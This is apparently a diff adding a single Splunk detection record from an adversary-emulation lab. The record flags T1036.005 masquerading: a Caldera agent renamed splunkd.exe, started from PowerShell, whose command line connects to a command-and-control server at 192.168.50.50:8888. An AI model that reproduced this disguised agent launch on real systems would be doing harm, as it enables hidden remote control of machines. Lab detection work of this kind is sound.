@@ -1,0 +1,1 @@
+{"search_name":"T1036.005 Masquerading splunkd.exe (wrong path)","result":{"_time":"1796678000.000","host":"win-target","User":"WIN-TARGET\\labadmin","Image":"C:\\CalderaAgent\\splunkd.exe","ParentImage":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"\"C:\\CalderaAgent\\splunkd.exe\" -server http://192.168.50.50:8888 -group red"}}
